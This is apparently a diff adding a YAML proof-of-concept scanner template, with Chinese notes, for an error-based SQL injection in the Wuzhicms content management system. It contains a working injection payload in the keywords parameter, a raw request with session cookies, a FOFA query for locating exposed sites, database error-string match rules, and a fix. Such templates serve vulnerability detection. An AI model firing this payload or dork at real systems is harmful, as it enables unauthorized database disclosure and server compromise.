@@ -1,0 +1,94 @@
+Id:
+VulnIde: 'vuln-Tss-0728-2'
+Name: 'W7-1五指-CMS-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/wuzhicms/www/index.php?m=core&f=copyfrom&v=listing&_su=wuzhicms&_menuid=&_submenuid=&keywords=1''+and+updatexml(1,concat(0x7e,user(),0x7e),1)--+'
+    Headers: |-
+      Cookie: PHPSESSID=ksseka5o8h3uddif5fu5lg40o8; obx_uid=1cb4pZ1qorFxANaaCQwZfEyl9E0WXy3yDx9rxh%2Fw; obx_username=3d1faNRpX1X9558RZcX%2BsTj3TODLf8KIKJQBVzeTHejNpw; obx_wz_name=05136m6KKBb9sIKVHUpTS%2FGhLE0vQFZP7kNsMc8PKmqTPg; obx_siteid=57149wjMJ%2BFasAXaVww%2BrHig2p8I876P%2BaE6%2FYuD
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】W7-1五指-CMS-SQL
+
+  漏洞描述：
+
+  Wuzhicms 
+  内容管理系统
+  的/core/admin/copyfrom.php $keywords参数存在SQL注入漏洞，经过身份验证的攻击者可通过该漏洞获取数据库中的信息之外，甚至在高权限的情况可向服务器中写入木马，进一步获取服务器系统权限。
+
+  影响版本：
+
+  Wuzhicms 
+
+  # 网站图片:
+
+  网络测绘:
+
+  # fofa语法：
+
+  body:"北京五指互联科技有限公司"
+
+  漏洞复现:
+
+  漏洞url
+
+  /index.php?m=core&f=copyfrom&v=listing&_su=wuzhicms
+
+  点击搜索抓包 
+
+  payload：
+
+  GET /wuzhicms/www/index.php?m=core&f=copyfrom&v=listing&_su=wuzhicms&_menuid=&_submenuid=&keywords=1'+and+updatexml(1,concat(0x7e,user(),0x7e),1)--+ HTTP/1.1
+  Host: 192.168.1.59
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Upgrade-Insecure-Requests: 1
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Cookie: PHPSESSID=ksseka5o8h3uddif5fu5lg40o8; obx_uid=1cb4pZ1qorFxANaaCQwZfEyl9E0WXy3yDx9rxh%2Fw; obx_username=3d1faNRpX1X9558RZcX%2BsTj3TODLf8KIKJQBVzeTHejNpw; obx_wz_name=05136m6KKBb9sIKVHUpTS%2FGhLE0vQFZP7kNsMc8PKmqTPg; obx_siteid=57149wjMJ%2BFasAXaVww%2BrHig2p8I876P%2BaE6%2FYuD
+  Accept-Encoding: gzip, deflate
+  Referer: http://192.168.1.59/wuzhicms/www//index.php?m=core&f=copyfrom&v=listing&_su=wuzhicms
+
+  效果图:
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-17550）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://192.168.1.59/wuzhicms/www//index.php?m=core&f=copyfrom&v=listing&_su=wuzhicms'
+PocType: yaml
+PocNum: 1
+Hash: ""
